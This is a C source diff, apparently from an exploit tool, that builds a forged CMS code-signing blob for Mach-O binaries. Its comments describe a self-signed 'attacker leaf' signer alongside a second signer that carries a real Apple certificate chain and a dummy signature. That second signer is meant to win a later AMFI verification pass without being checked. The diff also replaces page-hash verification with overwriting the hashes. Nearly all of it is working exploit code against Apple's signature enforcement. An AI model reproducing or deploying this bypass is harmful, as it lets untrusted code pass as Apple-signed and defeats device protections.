@@ -27,6 +27,8 @@ static void b_tlv_buf(B *b, uint8_t tag, const B *content){ b_tlv(b,tag,content-
 /* ---------- DER constants ---------- */
 static const uint8_t OID_SHA256[] = {0x06,0x09,0x60,0x86,0x48,0x01,0x65,0x03,0x04,0x02,0x01};
 static const uint8_t OID_SHA256_RSA[] = {0x06,0x09,0x2a,0x86,0x48,0x86,0xf7,0x0d,0x01,0x01,0x0b};
+static const uint8_t OID_SHA384[] = {0x06,0x09,0x60,0x86,0x48,0x01,0x65,0x03,0x04,0x02,0x02};
+static const uint8_t OID_SHA384_RSA[] = {0x06,0x09,0x2a,0x86,0x48,0x86,0xf7,0x0d,0x01,0x01,0x0c};
 static const uint8_t OID_SIGNED_DATA[] = {0x06,0x09,0x2a,0x86,0x48,0x86,0xf7,0x0d,0x01,0x07,0x02};
 static const uint8_t OID_DATA[] = {0x06,0x09,0x2a,0x86,0x48,0x86,0xf7,0x0d,0x01,0x07,0x01};
 static const uint8_t OID_CONTENT_TYPE[] = {0x06,0x09,0x2a,0x86,0x48,0x86,0xf7,0x0d,0x01,0x09,0x03};
@@ -69,63 +71,69 @@ static void build_sid(B *sid, X509 *cert){
     p=NULL; l=i2d_ASN1_INTEGER(X509_get_serialNumber(cert),&p); if(l>0){ b_put(sid,p,l); OPENSSL_free(p); }
 }
 
-static void build_signer_info(B *out, X509 *cert, const B *attrs_content_or_null, const uint8_t *sig, size_t siglen){
+static void build_signer_info(B *out, X509 *cert, const B *attrs_content_or_null,
+                              const uint8_t *digest_oid, size_t digest_oid_len,
+                              const uint8_t *sig_oid, size_t sig_oid_len,
+                              const uint8_t *sig, size_t siglen){
     B content; b_init(&content);
     static const uint8_t INT1[]={0x02,0x01,0x01};
     b_put(&content,INT1,sizeof(INT1));
     B sid; b_init(&sid); build_sid(&sid,cert); B sid_tlv; b_init(&sid_tlv); b_tlv_buf(&sid_tlv,0x30,&sid); b_put(&content,sid_tlv.p,sid_tlv.n);
-    B alg; b_init(&alg); append_algid(&alg,OID_SHA256,sizeof(OID_SHA256)); b_put(&content,alg.p,alg.n);
+    B alg; b_init(&alg); append_algid(&alg,digest_oid,digest_oid_len); b_put(&content,alg.p,alg.n);
     if(attrs_content_or_null){ B sa; b_init(&sa); b_tlv_buf(&sa,0xA0,attrs_content_or_null); b_put(&content,sa.p,sa.n); b_free(&sa); }
-    B salg; b_init(&salg); append_algid(&salg,OID_SHA256_RSA,sizeof(OID_SHA256_RSA)); b_put(&content,salg.p,salg.n);
+    B salg; b_init(&salg); append_algid(&salg,sig_oid,sig_oid_len); b_put(&content,salg.p,salg.n);
     B sigtlv; b_init(&sigtlv); b_tlv(&sigtlv,0x04,sig,siglen); b_put(&content,sigtlv.p,sigtlv.n);
     b_tlv_buf(out,0x30,&content);
     b_free(&content); b_free(&sid); b_free(&sid_tlv); b_free(&alg); b_free(&salg); b_free(&sigtlv);
 }
 
-/* Build CMS DER for content=cd_blob, agility=cdhash20. Returns malloc'd buffer in out. */
+/* Build CMS DER for content=cd_blob, agility=cdhash20.
+ * Signer A: SHA-256 attacker leaf (self-signed L), valid signature + hash agility.
+ * Signer B: SHA-384 signer with real Apple leaf SID and real 3-cert Apple chain;
+ *           signature is not validated by the chain-check pass, but digestType 8
+ *           outranks signer A in the second AMFI pass.
+ * Returns malloc'd buffer in out. */
 static int build_cms(const uint8_t *cd, size_t cdlen, const uint8_t *cdhash20, uint8_t **out, size_t *outlen){
     int ok=0;
-    X509 *certL=NULL,*certA=NULL,*certT=NULL,*certE=NULL; EVP_PKEY *keyL=NULL,*keyT=NULL;
-    uint8_t *derL=NULL,*derA=NULL,*derT=NULL,*derE=NULL; int lenL=0,lenA=0,lenT=0,lenE=0;
-    B attrs; b_init(&attrs); B sa_set; b_init(&sa_set); B siA; b_init(&siA); B siB; b_init(&siB); B siC; b_init(&siC);
+    X509 *certL=NULL,*certLeaf=NULL,*certInter=NULL,*certRoot=NULL; EVP_PKEY *keyL=NULL;
+    uint8_t *derL=NULL,*derLeaf=NULL,*derInter=NULL,*derRoot=NULL; int lenL=0,lenLeaf=0,lenInter=0,lenRoot=0;
+    B attrs; b_init(&attrs); B sa_set; b_init(&sa_set); B siA; b_init(&siA); B siB; b_init(&siB);
     B certs; b_init(&certs); B sdata; b_init(&sdata); B ci; b_init(&ci);
-    uint8_t content_hash[32]; uint8_t *sigA=NULL,*sigT=NULL; size_t sigAlen=0,sigTlen=0;
-    certL=load_cert(CT261_CERT_L_PEM); certA=load_cert(CT261_CERT_A_PEM); certT=load_cert(CT261_CERT_T_PEM); certE=load_cert(CT261_CERT_E_PEM);
-    keyL=load_key(CT261_KEY_L_PEM); keyT=load_key(CT261_KEY_T_PEM);
-    if(!certL||!certA||!certT||!certE||!keyL||!keyT) goto end;
+    uint8_t content_hash[32]; uint8_t *sigA=NULL; size_t sigAlen=0;
+    certL=load_cert(CT261_CERT_L_PEM); certLeaf=load_cert(CT261_CERT_APPLE_LEAF_PEM); certInter=load_cert(CT261_CERT_APPLE_INTER_PEM); certRoot=load_cert(CT261_CERT_APPLE_ROOT_PEM);
+    keyL=load_key(CT261_KEY_L_PEM);
+    if(!certL||!certLeaf||!certInter||!certRoot||!keyL) goto end;
     if(!sha256_buf(cd,cdlen,content_hash)) goto end;
 
-    /* signedAttrs content */
+    /* signedAttrs content for SHA-256 signer A */
     { B oct; b_init(&oct); b_tlv(&oct,0x04,content_hash,32); append_attr(&attrs,OID_MESSAGE_DIGEST,sizeof(OID_MESSAGE_DIGEST),oct.p,oct.n); b_free(&oct); }
     append_attr(&attrs,OID_CONTENT_TYPE,sizeof(OID_CONTENT_TYPE),OID_DATA,sizeof(OID_DATA));
     { B agseq_content; b_init(&agseq_content); b_put(&agseq_content,OID_SHA256,sizeof(OID_SHA256)); B oct; b_init(&oct); b_tlv(&oct,0x04,cdhash20,20); b_put(&agseq_content,oct.p,oct.n); B agseq; b_init(&agseq); b_tlv_buf(&agseq,0x30,&agseq_content); append_attr(&attrs,OID_AGILITY_V2,sizeof(OID_AGILITY_V2),agseq.p,agseq.n); b_free(&agseq_content); b_free(&oct); b_free(&agseq); }
     b_tlv_buf(&sa_set,0x31,&attrs);
     if(!rsa_sign_sha256(keyL,sa_set.p,sa_set.n,&sigA,&sigAlen)) goto end;
-    if(!rsa_sign_sha256(keyT,cd,cdlen,&sigT,&sigTlen)) goto end;
-    build_signer_info(&siA,certL,&attrs,sigA,sigAlen);
-    build_signer_info(&siB,certT,NULL,sigT,sigTlen);
-    { uint8_t dummy[256]; memset(dummy,0x42,sizeof(dummy)); build_signer_info(&siC,certE,NULL,dummy,sizeof(dummy)); }
+    build_signer_info(&siA,certL,&attrs,OID_SHA256,sizeof(OID_SHA256),OID_SHA256_RSA,sizeof(OID_SHA256_RSA),sigA,sigAlen);
+    { uint8_t dummy[256]; memset(dummy,0x42,sizeof(dummy)); build_signer_info(&siB,certLeaf,NULL,OID_SHA384,sizeof(OID_SHA384),OID_SHA384_RSA,sizeof(OID_SHA384_RSA),dummy,sizeof(dummy)); }
 
-    lenL=cert_der(certL,&derL); lenA=cert_der(certA,&derA); lenT=cert_der(certT,&derT); lenE=cert_der(certE,&derE);
-    if(lenL<=0||lenA<=0||lenT<=0||lenE<=0) goto end;
-    b_put(&certs,derL,lenL); b_put(&certs,derA,lenA); b_put(&certs,derT,lenT); b_put(&certs,derE,lenE);
+    lenL=cert_der(certL,&derL); lenLeaf=cert_der(certLeaf,&derLeaf); lenInter=cert_der(certInter,&derInter); lenRoot=cert_der(certRoot,&derRoot);
+    if(lenL<=0||lenLeaf<=0||lenInter<=0||lenRoot<=0) goto end;
+    b_put(&certs,derL,lenL); b_put(&certs,derLeaf,lenLeaf); b_put(&certs,derInter,lenInter); b_put(&certs,derRoot,lenRoot);
 
     /* SignedData content */
     static const uint8_t INT1[]={0x02,0x01,0x01};
     b_put(&sdata,INT1,sizeof(INT1));
-    { B dg; b_init(&dg); B a; b_init(&a); append_algid(&a,OID_SHA256,sizeof(OID_SHA256)); B set; b_init(&set); b_tlv_buf(&set,0x31,&a); b_put(&sdata,set.p,set.n); b_free(&dg); b_free(&a); b_free(&set); }
+    { B dg; b_init(&dg); B a; b_init(&a); append_algid(&a,OID_SHA256,sizeof(OID_SHA256)); b_put(&dg,a.p,a.n); b_free(&a); B a2; b_init(&a2); append_algid(&a2,OID_SHA384,sizeof(OID_SHA384)); b_put(&dg,a2.p,a2.n); b_free(&a2); B set; b_init(&set); b_tlv_buf(&set,0x31,&dg); b_put(&sdata,set.p,set.n); b_free(&dg); b_free(&set); }
     { B enc; b_init(&enc); b_tlv(&enc,0x30,OID_DATA,sizeof(OID_DATA)); b_put(&sdata,enc.p,enc.n); b_free(&enc); }
     { B certset; b_init(&certset); b_tlv_buf(&certset,0xA0,&certs); b_put(&sdata,certset.p,certset.n); b_free(&certset); }
-    { B sis; b_init(&sis); b_put(&sis,siA.p,siA.n); b_put(&sis,siB.p,siB.n); b_put(&sis,siC.p,siC.n); B sitlv; b_init(&sitlv); b_tlv_buf(&sitlv,0x31,&sis); b_put(&sdata,sitlv.p,sitlv.n); b_free(&sis); b_free(&sitlv); }
+    { B sis; b_init(&sis); b_put(&sis,siA.p,siA.n); b_put(&sis,siB.p,siB.n); B sitlv; b_init(&sitlv); b_tlv_buf(&sitlv,0x31,&sis); b_put(&sdata,sitlv.p,sitlv.n); b_free(&sis); b_free(&sitlv); }
     { B sdtlv; b_init(&sdtlv); b_tlv_buf(&sdtlv,0x30,&sdata); B ctx; b_init(&ctx); b_tlv_buf(&ctx,0xA0,&sdtlv); b_put(&ci,OID_SIGNED_DATA,sizeof(OID_SIGNED_DATA)); b_put(&ci,ctx.p,ctx.n); b_free(&sdtlv); b_free(&ctx); }
     { B ci_final; b_init(&ci_final); b_tlv_buf(&ci_final,0x30,&ci); *out=ci_final.p; *outlen=ci_final.n; ci_final.p=NULL; ci_final.n=0; }
     ok=1;
 end:
-    if(certL) X509_free(certL); if(certA) X509_free(certA); if(certT) X509_free(certT); if(certE) X509_free(certE);
-    if(keyL) EVP_PKEY_free(keyL); if(keyT) EVP_PKEY_free(keyT);
-    if(derL) OPENSSL_free(derL); if(derA) OPENSSL_free(derA); if(derT) OPENSSL_free(derT); if(derE) OPENSSL_free(derE);
-    free(sigA); free(sigT);
-    b_free(&attrs); b_free(&sa_set); b_free(&siA); b_free(&siB); b_free(&siC); b_free(&certs); b_free(&sdata); b_free(&ci);
+    if(certL) X509_free(certL); if(certLeaf) X509_free(certLeaf); if(certInter) X509_free(certInter); if(certRoot) X509_free(certRoot);
+    if(keyL) EVP_PKEY_free(keyL);
+    if(derL) OPENSSL_free(derL); if(derLeaf) OPENSSL_free(derLeaf); if(derInter) OPENSSL_free(derInter); if(derRoot) OPENSSL_free(derRoot);
+    free(sigA);
+    b_free(&attrs); b_free(&sa_set); b_free(&siA); b_free(&siB); b_free(&certs); b_free(&sdata); b_free(&ci);
     return ok;
 }
 
@@ -217,14 +225,12 @@ int ct261_sign_macho(const char *path){
     wr64le(file+le_off+48,new_le_filesize);
     if(new_le_filesize>le_vmsize) wr64le(file+le_off+32,align_up(new_le_filesize,0x4000));
 
-    /* Recompute CD code slot 0 (page 0) hash and verify all page hashes */
-    uint8_t page_hash[32]; if(!sha256_buf(file,1u<<pageShift,page_hash)){ fprintf(stderr,"sha256 page0 failed\n"); return 7; }
-    if(hashOffset+hashSize>cd_len){ fprintf(stderr,"bad hashOffset\n"); return 7; }
-    memcpy(cd+hashOffset,page_hash,32);
+    /* Recompute all CD code slot hashes after header patch (load commands may span multiple pages) */
+    if(hashOffset+hashSize>cd_len || hashOffset+(size_t)nCode*hashSize>cd_len){ fprintf(stderr,"bad hashOffset/nCode\n"); return 7; }
     for(uint32_t i=0;i<nCode;i++){
         size_t start=(size_t)i<<pageShift, end=start+(1u<<pageShift); if(end>codeLimit) end=codeLimit;
         uint8_t h[32]; if(!sha256_buf(file+start,end-start,h)) return 7;
-        if(memcmp(cd+hashOffset+i*hashSize,h,32)!=0){ fprintf(stderr,"page %u hash mismatch\n",i); return 7; }
+        memcpy(cd+hashOffset+i*hashSize,h,32);
     }
     /* CD hash = SHA256(final CD blob)[0:20] */
     uint8_t cdhash[32]; if(!sha256_buf(cd,cd_len,cdhash)) return 7;
